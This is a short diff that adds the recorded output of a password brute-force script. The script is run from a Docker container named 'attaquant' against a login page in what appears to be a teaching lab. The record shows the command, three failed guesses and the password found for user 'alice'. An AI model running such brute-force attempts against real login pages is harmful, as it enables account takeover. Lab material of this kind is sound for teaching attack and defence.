@@ -1,0 +1,7 @@
+# docker compose exec attaquant python3 /scripts/brute_login.py --user alice
+[*] Cible http://web/login.php  utilisateur=alice  (15 essais)
+
+[-] password
+[-] 123456
+[-] azerty
+[+] TROUVÉ  alice : soleil
